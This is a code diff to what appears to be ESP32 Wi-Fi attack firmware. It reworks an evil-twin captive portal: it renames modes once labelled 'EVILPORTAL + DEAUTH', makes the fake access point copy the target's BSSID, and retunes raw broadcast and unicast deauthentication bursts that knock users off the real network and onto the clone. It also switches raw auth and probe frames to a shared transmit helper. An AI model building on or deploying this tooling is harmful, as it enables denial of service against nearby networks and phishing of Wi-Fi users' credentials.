@@ -345,8 +345,9 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
   } else if (typ == 0) {
     uint8_t st = (fc >> 4) & 0x0F;
     if ((st == 0 || st == 2 || st == 11) && memcmp(a1, gCloneMac, 6) == 0) {
+      // Clone is live: flag the join but still learn the client below.
       gAssocPending = true;
-      return;
+      if (st == 11) return;
     }
     if (st == 8 || st == 5) {
       learnAp(a2, gSniffCh);
@@ -1185,8 +1186,8 @@ void beaconTest(UI &ui) {
     p += 8;
     *p++ = 0x64;                 // beacon interval 100
     *p++ = 0x00;
-    *p++ = 0x31;                 // capability: ESS
-    *p++ = 0x04;
+    *p++ = 0x21;                 // capability: ESS + short preamble
+    *p++ = 0x00;
     *p++ = 0x00;                 // SSID IE
     *p++ = (uint8_t)slen;
     memcpy(p, ssid, slen);
@@ -1768,9 +1769,9 @@ void portalTest(UI &ui) {
   int H = t.height();
 
   static const char *modes[] = {
-      "EVILPORTAL + DEAUTH",
-      "DEAUTH + CLONE",
-      "NEW SSID + LOGIN",
+      "CAPTIVE CLONE",
+      "TWIN BROADCAST",
+      "NEW SSID + PAGE",
   };
   int mode = ui.menu("PORTAL MODE", modes, 3, true);
   if (mode < 0) {
@@ -1864,16 +1865,13 @@ void portalTest(UI &ui) {
     // Reserve one byte when a suffix will be appended: softAP rejects a
     // 33-byte SSID, and a silent truncation mid-UTF-8 is worse than a short
     // name. The suffix is added below, so the limit depends on it.
-    bool willSuffix = (mode == 0 && haveTarget && !knownKeyFor(target.ssid).length());
-    size_t n = utf8Trim(apSsid.c_str(), willSuffix ? 31 : 32);
+    size_t n = utf8Trim(apSsid.c_str(), 31);
     apSsid = apSsid.substring(0, n);
-    // Only the clone mode adopts the target BSSID. A portal sharing the real
-    // AP's MAC cannot tell its own deauth frames from the clone's, so each
-    // burst also evicted the phone that had just joined the page.
-    cloneBssid = (mode == 1);
-    if (mode == 0 && !knownKeyFor(target.ssid).length()) {
-      apSsid += "_";
-    }
+    // Both twin modes adopt the target BSSID so the original entry collapses
+    // into one row in the phone's scan list. Broadcast kicks fire only while
+    // the clone has no guests, and unicast skips every MAC in our own
+    // association list, so a shared BSSID no longer evicts our own phone.
+    cloneBssid = (mode <= 1 && haveTarget);
     shownSsid = apSsid;
   }
 
@@ -2236,13 +2234,18 @@ void portalTest(UI &ui) {
   int joinFlaps = 0;
   int prevJoined = 0;
   int joined = 0;
+  int zeroPolls = 0;
+  uint32_t lastZero = 0;
+  uint32_t lastPoll = 0;
+  uint32_t lastBcast = 0;
   bool kickQuiet = false;
   int lastHits = -1;
   uint32_t lastDraw = 0;
   const char *modeName =
-      mode == 0 ? "EVILPORTAL" : (mode == 1 ? "DEAUTH+CLONE" : "NEW SSID");
+      mode == 0 ? "CAPTIVE CLONE" : (mode == 1 ? "TWIN BCAST" : "NEW SSID");
 
   while (digitalRead(0) == HIGH) {
+    if (ui.backTapped()) break;
     if (ui.touch().pressed()) {
       ui.waitRelease(400);
       break;
@@ -2251,21 +2254,26 @@ void portalTest(UI &ui) {
     dns.processNextRequest();
     server.handleClient();
 
-    if (gAssocPending) {
-      gAssocPending = false;
-      pauseUntil = millis() + 4000;
-    }
-
     // Poll associations quickly: a 500 ms gap meant half a second of our own
     // deauth chasing the phone off the clone right after it associated.
     if (doDeauth) {
       if (hits != lastHits) pauseUntil = millis() + 7000;
-      if (millis() - lastDisassoc >= 120) {
+      if (millis() - lastPoll >= 120) {
+        lastPoll = millis();
         wifi_sta_list_t staList;
         memset(&staList, 0, sizeof(staList));
         if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) {
           joined = staList.num;
           cacheJoined(staList);
+        }
+        if (gAssocPending) {
+          gAssocPending = false;
+          pauseUntil = millis() + 4000;
+        }
+        if (joined > 0) zeroPolls = 0;
+        else if (millis() - lastZero >= 400) {
+          lastZero = millis();
+          if (zeroPolls < 4) zeroPolls++;
         }
       }
       if (joined > 0) pauseUntil = millis() + 5000;
@@ -2281,22 +2289,29 @@ void portalTest(UI &ui) {
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
-    // Unicast first, broadcast only as a fallback while nobody has joined.
-    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 220) {
-      lastDisassoc = millis();
-      int kicked = kickLearned(seq, target.bssid, 12);
-      if (mode == 0 && kicked == 0 && joined == 0) {
-        uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
-                         0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
-        memcpy(f + 10, target.bssid, 6);
-        memcpy(f + 16, target.bssid, 6);
-        f[24] = 0x07;
-        for (int r = 0; r < 2; r++) {
+    if (doDeauth && !kickQuiet) {
+      uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
+                       0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+      memcpy(f + 10, target.bssid, 6);
+      memcpy(f + 16, target.bssid, 6);
+      f[24] = 0x07;
+      auto burst = [&](int cnt) {
+        for (int r = 0; r < cnt; r++) {
           uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
           f[22] = (uint8_t)(sc & 0xFF);
           f[23] = (uint8_t)(sc >> 8);
           rawTx(f, sizeof(f));
         }
+      };
+      if (mode == 1) {
+        if (millis() - lastBcast >= 150) {
+          lastBcast = millis();
+          burst(3);
+        }
+      } else if (joined == 0 && zeroPolls >= 3 &&
+                 millis() - lastBcast >= 220) {
+        lastBcast = millis();
+        if (kickLearned(seq, target.bssid, 12) == 0) burst(2);
       }
     }
 
@@ -2354,7 +2369,7 @@ void portalTest(UI &ui) {
       }
       if (bssidFail) {
         char wb[32];
-        ui.textFit("BSSID CLONE FAILED", wb, sizeof(wb), 150, 1);
+        ui.textFit("CLONE FAILED - SUFFIXED", wb, sizeof(wb), 150, 1);
         t.setTextColor(C_BAD, C_BG);
         t.drawString(wb, 12, 172, 1);
       }
@@ -3346,7 +3361,7 @@ void sendAuthFrame(const uint8_t *ap) {
   f[24] = 0x00; f[25] = 0x00;  // open system
   f[26] = 0x01; f[27] = 0x00;  // transaction seq 1
   f[28] = 0x00; f[29] = 0x00;  // status 0
-  esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+  rawTx(f, sizeof(f));
 }
 
 void sendProbeFrame() {
@@ -3364,7 +3379,7 @@ void sendProbeFrame() {
   f[30] = 0x01; f[31] = 0x02;  // rates
   f[32] = 0x82; f[33] = 0x84;
   f[34] = 0x03; f[35] = 0x01; f[36] = 0x01;  // DS param
-  esp_wifi_80211_tx(WIFI_IF_STA, f, 37, false);
+  rawTx(f, 37);
 }
 }  // namespace
 
